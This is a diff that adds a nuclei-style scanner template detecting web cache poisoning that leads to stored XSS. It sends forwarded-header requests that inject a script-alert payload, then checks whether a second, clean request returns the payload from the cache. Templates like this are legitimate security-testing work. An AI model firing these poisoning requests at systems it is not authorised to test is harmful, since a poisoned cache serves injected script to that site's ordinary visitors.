@@ -1,0 +1,50 @@
+id: cache-poisoning-xss
+name: Cache Poisoning - Stored XSS
+author: melbadry9,xelkomy,akincibor
+severity: high
+description: Cache Poisoning leads to Stored XSS.
+tags:
+- cache
+- generic
+- xss
+- vuln
+- nuclei
+references:
+- https://blog.melbadry9.xyz/fuzzing/nuclei-cache-poisoning
+- https://portswigger.net/research/practical-web-cache-poisoning
+- https://portswigger.net/web-security/web-cache-poisoning
+info:
+  cwe-id: CWE-80
+  imported-from: nuclei
+variables:
+  cache_key: ktefvh
+  cache_header: tmievk
+  xss_payload: '"></script><script>alert(document.domain);</script>'
+requests:
+- raw:
+  - 'GET /?ktefvh=1 HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Forwarded-Prefix: tmievk.xfp"></script><script>alert(document.domain);</script>
+
+    X-Forwarded-Host: tmievk.xfh"></script><script>alert(document.domain);</script>
+
+    X-Forwarded-For: tmievk.xff"></script><script>alert(document.domain);</script>
+
+
+    '
+  - 'GET /?ktefvh=1 HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_2, cache_header)
+    - contains(body_2, xss_payload)
